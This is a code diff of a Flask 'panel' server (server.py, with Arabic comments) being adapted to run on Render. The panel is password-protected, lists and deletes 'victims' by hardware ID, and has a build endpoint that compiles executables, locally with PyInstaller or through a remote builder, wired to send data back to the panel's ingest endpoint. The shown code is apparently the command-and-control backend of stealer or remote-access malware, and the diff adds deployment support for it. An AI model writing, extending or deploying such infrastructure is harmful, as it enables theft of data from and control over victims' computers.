@@ -1,13 +1,16 @@
-# server.py — أضفت زر تحميل مباشر بعد البناء
-import os, json, time, secrets, base64, hashlib, sqlite3, threading, subprocess, sys, shutil
+# server.py — Render-compatible
+import os, json, time, secrets, base64, hashlib, sqlite3
 from pathlib import Path
 from flask import Flask, request, render_template_string, redirect, session, jsonify, send_file
 
 app = Flask(__name__)
 app.secret_key = os.environ.get("SECRET_KEY", secrets.token_hex(32))
 
-DB = "panel.db"
-BUILDS_DIR = Path("builds"); BUILDS_DIR.mkdir(exist_ok=True)
+# Render persistent disk → /var/data (لو مافيه disk، استخدم /tmp)
+DATA_DIR = Path(os.environ.get("DATA_DIR", "/var/data" if os.path.isdir("/var/data") else "data"))
+DATA_DIR.mkdir(parents=True, exist_ok=True)
+DB = str(DATA_DIR / "panel.db")
+BUILDS_DIR = DATA_DIR / "builds"; BUILDS_DIR.mkdir(exist_ok=True)
 PASSWORD = os.environ.get("PANEL_PASSWORD", "bb123")
 
 def db():
@@ -51,6 +54,10 @@ def dashboard():
     if not session.get("auth"): return redirect("/")
     return render_template_string(DASH_HTML)
 
+@app.route("/healthz")
+def healthz():
+    return "ok", 200
+
 # ---------- API ----------
 @app.route("/api/victims")
 def api_victims():
@@ -71,15 +78,28 @@ def api_delete(hwid):
 @app.route("/api/build", methods=["POST"])
 def api_build():
     if not auth_ok(): return jsonify({"error": "auth"}), 401
-    from builder import build
+    # على Render ما نبني — نرجع رابط GitHub Actions أو builder خارجي
+    builder_url = os.environ.get("BUILDER_URL", "").strip()
+    if builder_url:
+        import urllib.request
+        try:
+            req = urllib.request.Request(builder_url + "/api/build", method="POST",
+                headers={"X-API-KEY": PASSWORD, "Content-Type": "application/json"},
+                data=json.dumps({"panel_url": os.environ.get("PANEL_URL", "")}).encode())
+            with urllib.request.urlopen(req, timeout=90) as r:
+                return jsonify(json.loads(r.read().decode()))
+        except Exception as e:
+            return jsonify({"ok": False, "error": f"builder unreachable: {e}"}), 502
+    # fallback: pyinstaller محلي (لو الـ plan يسمح)
     try:
-        fn = build()
+        from builder import build
+        fn = build(api_url=os.environ.get("PANEL_URL", "http://127.0.0.1:5000") + "/api/ingest")
+        c = db()
+        c.execute("INSERT INTO builds(created,filename) VALUES(?,?)", (time.time(), fn))
+        c.commit(); c.close()
+        return jsonify({"ok": True, "file": fn, "url": f"/download/{fn}"})
     except Exception as e:
-        return jsonify({"ok": False, "error": str(e)}), 500
-    c = db()
-    c.execute("INSERT INTO builds(created,filename) VALUES(?,?)", (time.time(), fn))
-    c.commit(); c.close()
-    return jsonify({"ok": True, "file": fn, "url": f"/download/{fn}"})
+        return jsonify({"ok": False, "error": f"build failed on render (use BUILDER_URL): {e}"}), 500
 
 @app.route("/download/<fn>")
 def download(fn):
